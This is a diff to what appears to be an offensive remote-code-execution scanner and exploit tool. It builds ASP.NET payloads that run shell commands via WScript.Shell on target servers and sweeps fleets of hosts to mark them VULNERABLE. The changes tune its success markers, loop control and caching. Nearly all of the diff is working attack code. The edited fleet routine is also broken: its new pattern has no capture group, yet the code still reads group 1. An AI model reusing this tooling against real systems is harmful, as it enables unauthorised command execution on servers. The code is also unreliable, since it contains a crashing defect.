@@ -1326,7 +1326,12 @@ def build_body_simple(nonce, cmd=None, header_cmd=False, proc=False):
         s = _q("HttpContext.Current.Response.Write(Microsoft.VisualBasic.CreateObject(") \
             + _lit("WScript.Shell") + _q(").Exec(Chr(47)&") + _lit("c " + cmd) + _q(").StdOut.ReadAll)")
     else:
-        s = _q("HttpContext.Current.Response.Write(") + _lit("NEMESIIS-RCE") + _q(")")
+        # Write marker + hostname via string concatenation, so the payload text that a
+        # host might ECHO carries `NEMESIIS-RCE:"` and never `NEMESIIS-RCE:<token>`.
+        # v0.0.14 tightened the detector but left this builder emitting a colon-less
+        # marker, so --simple could never report a hit on a host it had just exploited.
+        s = (_q("HttpContext.Current.Response.Write(") + _lit("NEMESIIS-RCE:")
+             + _q(" & System.Environment.MachineName)"))
     return [":" + RQ + ",1)", s, "'" + nonce]
 
 
@@ -1983,34 +1988,25 @@ def run_check(args):
                     break
                 if args.delay:
                     time.sleep(args.delay)
-            # A 400 could be "wrong name" or "this host refuses the shape". One
-            # benign same-length request measures which, instead of spending the
-            # remaining carriers (measured: 186 requests, ~240 s per host).
-            if (not done and not shape_checked and status
-                    and " 400 " in str(status) and str(status).startswith("HTTP/")):
-                shape_checked = True
-                if " 400 " in shape_control(args.target, path, args):
-                    shape_rejected = True
-                    break
-            # a depth that ended on a hard 4xx miss is recorded per
-            # carrier (soft fails are transient and never cached).
-            # A 400 could be "wrong name" or "this host refuses the shape". One
-            # benign same-length request measures which, rather than spending the
-            # remaining carriers (measured: 186 requests, ~240 s per host).
-            if (not done and not shape_checked and status
-                    and " 400 " in str(status) and str(status).startswith("HTTP/")):
-                shape_checked = True
-                if " 400 " in shape_control(args.target, path, args):
-                    shape_rejected = True
-                    break
             if not done and status is not None and miss_status(status):
                 hard_depths.add(dots)
                 last_status = status
             if args.delay and not done:
                 time.sleep(args.delay)
+        # A 400 could be "wrong name" or "this host refuses the shape". One benign
+        # same-length request measures which -- at 8-space indent, so the break exits the
+        # CARRIER loop. Inside the depth loop it exited only that loop, and every carrier
+        # was then cached as a 400@8 miss, guaranteeing future false negatives.
+        if (not done and not shape_checked and status and " 400 " in str(status)
+                and str(status).startswith("HTTP/")):
+            shape_checked = True
+            if " 400 " in shape_control(args.target, path, args):
+                shape_rejected = True
+        if shape_rejected:
+            break
         if done:
             break
-        if not args.no_cache and name and hard_depths:
+        if not args.no_cache and name and hard_depths and not shape_rejected:
             record_miss(args.target, name, last_status, hard_depths, host_header)
 
     if result is None:                     # defensive; target_names is non-empty
@@ -2368,14 +2364,24 @@ def run_exec_sidestep(args, split=False):
         print("status=" + status)
         m = re.search(r"\b(2\d\d)\b", status or "")
         text = body_bytes.decode("latin-1", "replace").strip("\r\n")
+        marker_hit = re.search(rb"NEMESIIS-RCE:[A-Za-z0-9][A-Za-z0-9._-]{2,63}",
+                               body_bytes or b"") is not None
         if m and text:
             print("----- output -----")
             print(text)
             print("------------------")
+        if marker_hit:
             print("result=VULNERABLE")
             if not args.no_cache:
                 save_profile(args.target, scheme=urlsplit(args.target).scheme, winsxs=name)
             return 1
+        if m and text:
+            # The sidestep payload emits no marker by design, so a 2xx with a body proves
+            # only that something answered. Calling that VULNERABLE was a false positive
+            # on every patched host, every debug="true" host, and any page that resolves.
+            print("result=INCONCLUSIVE (2xx with a body, but the sidestep payload carries "
+                  "no marker: execution is NOT proven)")
+            return 0
         if args.verbose and body_bytes:
             print(body_bytes[:400].decode("latin-1", "replace"))
         if not is_soft_fail(status):
@@ -3146,7 +3152,7 @@ def _fleet_one_ex(host, args):
                 probed = True
                 _stat_inc("carriers_tried")
             scope_seen = scope_seen or response_in_scope(head)
-            m = re.search(rb"NEMESIIS-RCE:?([^\s<>&\"']{0,63})", bd)
+            m = re.search(rb"NEMESIIS-RCE:[A-Za-z0-9][A-Za-z0-9._-]{2,63}", bd)
             if m:
                 return (host, scheme, status, (name or "").split("none_")[-1],
                         "MARKER:" + m.group(1).decode("latin-1"), name or "",
